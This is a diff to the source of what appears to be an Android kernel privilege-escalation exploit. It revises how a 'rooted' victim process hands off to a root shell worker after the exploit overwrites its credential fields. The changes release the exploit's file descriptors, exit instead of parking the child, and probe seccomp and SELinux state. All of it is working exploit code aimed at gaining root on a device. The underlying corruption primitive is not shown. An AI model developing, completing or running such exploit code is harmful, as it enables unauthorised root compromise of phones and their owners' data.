@@ -28,8 +28,10 @@ namespace lsprivilege::session::victim {
         if (poll(&pfd, 1, 3000) <= 0) return -1;
         return static_cast<int32_t>(read(fd, buf, bytes));
     }
-    /* rooted exits kfree the static init_cred (w2 stores it with no
- * get_cred). park forever, oom_score_adj -1000 so lmkd skips us. */
+    /* W2 patches the victim's own cred fields in place (no init_cred pointer
+ * swap/refcount teardown hazard), so normal handoff no longer keeps the
+ * rooted child parked. This helper remains only for the legacy 'P' command;
+ * oom_score_adj -1000 keeps lmkd from reclaiming it while parked. */
     static void park_child_process_forever(void) {
         support::UniqueFd adj(open("/proc/self/oom_score_adj", O_WRONLY | O_CLOEXEC));
         if (adj.valid()) {
@@ -172,24 +174,26 @@ namespace lsprivilege::session::victim {
         }
         pr_info("handoff: root shell worker pid=%d\n", worker);
         if (worker < 0) {
-            pr_warning("fork() for root shell failed errno=%d; parking rooted child\n", errno);
+            pr_warning("fork() for root shell failed errno=%d; exiting rooted child\n", errno);
             p.uid_write.reset();
-            park_child_process_forever();
+            _exit(1);
         }
         /* Release inherited exploit fds (the ashmem candidates point at the
-         * holder thread's stack-resident fops table) before parking forever.
-         * The worker's copies are CLOEXEC and close on exec. */
+         * holder thread's stack-resident fops table) before exiting. The
+         * worker's copies are CLOEXEC and close on exec. */
         for (int32_t fd = 3; fd < fd_limit; fd++) {
             if (fcntl(fd, F_GETFD) >= 0) close(fd);
         }
-        /* Drop the parked child's copies of stdio too: the worker keeps its
-         * own references, and releasing the parked copy lets the invoking
-         * terminal/pipe see EOF once the root shell exits. */
+        /* Drop the victim's copies of stdio too: the worker keeps its own
+         * references so the invoking terminal/pipe sees EOF once the root
+         * shell exits. The worker is reparented to init when this child exits.
+         * Exiting releases this process's mapping of the exploit binary, so
+         * the binary is no longer held with ETXTBSY after handoff. */
         close(STDIN_FILENO);
         close(STDOUT_FILENO);
         close(STDERR_FILENO);
         p.uid_write.reset();
-        park_child_process_forever();
+        _exit(0);
     }
 
     static pid_t spawn_child(VictimContext &p) {
@@ -270,8 +274,8 @@ namespace lsprivilege::session::victim {
         }
         pr_info("seccomp finit_module probe = 0x%x\n", code);
         /* SIGSYS (0xfffffffd) = filter kills; EPERM/ENOSYS = its RET_ERRNO actions.
-     * With init_cred + permissive SELinux a real probe fails with a normal
-     * errno instead. */
+     * With root credential fields + permissive SELinux a real probe fails
+     * with a normal errno instead. */
         if (code == 0xfffffffd || code == 0xfffffffe || code == 0xffffffff ||
             code == 1 || code == 38) {
             return 0;
